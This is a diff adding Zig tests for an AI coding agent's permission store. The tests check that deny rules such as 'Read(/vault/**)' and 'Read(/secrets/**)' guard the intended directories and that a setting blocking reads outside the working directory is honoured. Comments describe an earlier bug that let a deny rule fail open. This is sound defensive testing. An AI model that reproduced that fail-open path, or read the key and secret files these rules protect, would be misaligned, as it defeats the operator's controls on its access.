+    // as a filesystem path when its anchor is not absolute, so the documented
+    // "`<directory of file>/path`" row was not applied at all: the deny rule
+    // failed open over the very directory the policy file sits in, and
+    // "protected" an unrelated filesystem-root path instead.
+    const alloc = testing.allocator;
+    const test_helpers = @import("test_helpers.zig");
+    var tmp = testing.tmpDir(.{});
+    defer tmp.cleanup();
+    const cwd = try test_helpers.tmpDirCwd(alloc, &tmp);
+    defer alloc.free(cwd);
+
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.addSettingsFileRuleStringAnchored(
+        .deny,
+        .global,
+        "Read(/vault/**)",
+        "cfg/policy.json",
+        "--settings file",
+        .settings_directory,
+    );
+
+    const anchored = try std.fs.path.join(alloc, &.{ cwd, "cfg", "vault", "key.txt" });
+    defer alloc.free(anchored);
+    try testing.expect(store.readDeniesPath(cwd, anchored));
+
+    // Not the filesystem root the relative anchor used to fall back to, and
+    // not the working directory's own `vault` either -- an anchored
+    // `/dir/**` "matches only at [its] anchored location".
+    try testing.expect(!store.readDeniesPath(cwd, "/vault/key.txt"));
+    const wd_vault = try std.fs.path.join(alloc, &.{ cwd, "vault", "key.txt" });
+    defer alloc.free(wd_vault);
+    try testing.expect(!store.readDeniesPath(cwd, wd_vault));
+
+    // `--settings policy.json` names no directory at all: `<directory of
+    // file>` is then the directory the operator typed the flag in.
+    var bare = Store.init(alloc);
+    defer bare.deinit();
+    try bare.addSettingsFileRuleStringAnchored(
+        .deny,
+        .global,
+        "Read(/vault/**)",
+        "policy.json",
+        "--settings file",
+        .settings_directory,
+    );
+    try testing.expect(bare.readDeniesPath(cwd, wd_vault));
+    try testing.expect(!bare.readDeniesPath(cwd, "/vault/key.txt"));
+    try testing.expect(!bare.readDeniesPath(cwd, anchored));
+}
+
+test "bench-r21: loadFromSettingsJson gives each source the anchor the docs give it" {
+    // The wiring, end to end: the same `/vault/**` line in the project file
+    // and in the user file has to resolve in two different directories.
+    const alloc = testing.allocator;
+    const test_helpers = @import("test_helpers.zig");
+    var tmp = testing.tmpDir(.{});
+    defer tmp.cleanup();
+
+    try tmp.dir.createDirPath(rt.io, "work/.claude");
+    try tmp.dir.writeFile(rt.io, .{
+        .sub_path = "work/.claude/settings.json",
+        .data = "{\"permissions\":{\"deny\":[\"Read(/vault/**)\"]}}",
+    });
+    try tmp.dir.createDirPath(rt.io, ".zcode");
+    try tmp.dir.writeFile(rt.io, .{
+        .sub_path = ".zcode/settings.json",
+        .data = "{\"permissions\":{\"deny\":[\"Read(/secrets/**)\"]}}",
+    });
+
+    const home = try test_helpers.tmpDirCwd(alloc, &tmp);
+    defer alloc.free(home);
+    var home_override = try TestHomeOverride.install(home);
+    defer home_override.deinit();
+
+    const cwd = try test_helpers.tmpDirPath(alloc, &tmp, "work");
+    defer alloc.free(cwd);
+
+    var store = Store.init(alloc);
+    defer store.deinit();
+    try store.loadFromSettingsJson(alloc, cwd, null);
+
+    const project_hit = try std.fs.path.join(alloc, &.{ cwd, "vault", "key.txt" });
+    defer alloc.free(project_hit);
+    const project_miss = try std.fs.path.join(alloc, &.{ cwd, ".claude", "vault", "key.txt" });
+    defer alloc.free(project_miss);
+    try testing.expect(store.readDeniesPath(cwd, project_hit));
+    try testing.expect(!store.readDeniesPath(cwd, project_miss));
+
+    const user_hit = try std.fs.path.join(alloc, &.{ home, ".zcode", "secrets", "key.txt" });
+    defer alloc.free(user_hit);
+    const user_miss = try std.fs.path.join(alloc, &.{ cwd, "secrets", "key.txt" });
+    defer alloc.free(user_miss);
+    try testing.expect(store.readDeniesPath(cwd, user_hit));
+    try testing.expect(!store.readDeniesPath(cwd, user_miss));
+}
+
+test "bench-r21: blockReadsOutsideWorkingDirectories is read from any scope, like its write-side twin" {
+    // "To make Claude's file tools refuse paths outside the working
+    // directories in every permission mode, including `bypassPermissions`,
+    // set one or both of these keys to `true`". The read key had no reader at
+    // all, so the grant a bare `Read` allow rule carries had nothing to take
+    // it back.
+    const alloc = testing.allocator;
+    const test_helpers = @import("test_helpers.zig");
+    var tmp = testing.tmpDir(.{});
+    defer tmp.cleanup();
+
+    const cwd = try test_helpers.tmpDirCwd(alloc, &tmp);
+    defer alloc.free(cwd);
+    const home = try std.fs.path.join(alloc, &.{ cwd, "home" });
+    defer alloc.free(home);
+    try tmp.dir.createDirPath(rt.io, "home");
+    var home_override = try TestHomeOverride.install(home);
+    defer home_override.deinit();
+
+    // Absent: off, and the write-side key is untouched by it.
+    try testing.expect(!blockReadsOutsideWorkingDirectories(alloc, cwd, null));
+    try testing.expect(!blockWritesOutsideWorkingDirectories(alloc, cwd, null));
+
+    // Project settings set the READ key only.
+    try tmp.dir.createDirPath(rt.io, ".claude");
+    try tmp.dir.writeFile(rt.io, .{
+        .sub_path = ".claude/settings.json",
+        .data = "{\"permissions\":{\"blockReadsOutsideWorkingDirectories\":true}}",
+    });
+    try testing.expect(blockReadsOutsideWorkingDirectories(alloc, cwd, null));
+    try testing.expect(!blockWritesOutsideWorkingDirectories(alloc, cwd, null));
+
+    // The string spelling counts too, and so does a `--settings` file, which
+    // is how a CI job ships the key.
+    try tmp.dir.writeFile(rt.io, .{
+        .sub_path = ".claude/settings.json",
+        .data = "{\"permissions\":{}}",
+    });
+    try tmp.dir.writeFile(rt.io, .{
+        .sub_path = "flag.json",
+        .data = "{\"permissions\":{\"blockReadsOutsideWorkingDirectories\":\"true\"}}",
+    });
+    const flag = try std.fs.path.join(alloc, &.{ cwd, "flag.json" });
+    defer alloc.free(flag);
+    try testing.expect(blockReadsOutsideWorkingDirectories(alloc, cwd, flag));
+    try testing.expect(!blockReadsOutsideWorkingDirectories(alloc, cwd, null));
 }
